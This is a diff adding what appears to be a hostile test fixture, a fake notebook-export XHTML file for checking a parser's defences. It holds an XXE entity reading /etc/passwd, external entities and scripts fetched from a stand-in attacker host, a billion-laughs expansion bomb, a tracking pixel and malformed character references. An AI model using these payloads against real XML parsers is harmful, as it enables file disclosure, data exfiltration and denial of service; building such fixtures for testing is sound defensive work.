@@ -1,0 +1,30 @@
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE html [
+  <!ENTITY xxe SYSTEM "file:///etc/passwd">
+  <!ENTITY remote SYSTEM "https://attacker.invalid/entity.dtd">
+  <!ENTITY % param SYSTEM "https://attacker.invalid/param.dtd">
+  %param;
+  <!ENTITY lol "lol">
+  <!ENTITY lol1 "&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;">
+  <!ENTITY lol2 "&lol1;&lol1;&lol1;&lol1;&lol1;&lol1;&lol1;&lol1;&lol1;&lol1;">
+  <!ENTITY lol3 "&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;">
+  <!ENTITY lol4 "&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;">
+  <!ENTITY lol5 "&lol4;&lol4;&lol4;&lol4;&lol4;&lol4;&lol4;&lol4;&lol4;&lol4;">
+  <!ENTITY lol6 "&lol5;&lol5;&lol5;&lol5;&lol5;&lol5;&lol5;&lol5;&lol5;&lol5;">
+  <!ENTITY lol7 "&lol6;&lol6;&lol6;&lol6;&lol6;&lol6;&lol6;&lol6;&lol6;&lol6;">
+  <!ENTITY lol8 "&lol7;&lol7;&lol7;&lol7;&lol7;&lol7;&lol7;&lol7;&lol7;&lol7;">
+  <!ENTITY lol9 "&lol8;&lol8;&lol8;&lol8;&lol8;&lol8;&lol8;&lol8;&lol8;&lol8;">
+]>
+<html xmlns="http://www.w3.org/1999/xhtml"><head><meta charset="UTF-8"/>
+<link rel="stylesheet" href="https://attacker.invalid/track.css"/>
+<script src="https://attacker.invalid/x.js"></script></head>
+<body><div class="bodyContainer">
+<div class="notebookFor">Notebook Export</div>
+<div class="bookTitle">Entity Book &xxe;</div>
+<div class="authors">Bomb, Laughing &lol9;</div>
+<div class="sectionHeading">Chapter &remote;</div>
+<div class="noteHeading">Highlight(<span class="highlight_yellow">yellow</span>) - Location 10</div>
+<div class="noteText">Before &lol9; after &xxe; <img src="https://attacker.invalid/pixel.gif"/></div>
+<div class="noteHeading">Highlight(<span class="highlight_yellow">yellow</span>) - Location 20</div>
+<div class="noteText"><![CDATA[cdata section]]> &#x202E;numeric bidi &#0; &#xD800; &#1114112;</div>
+</div></body></html>
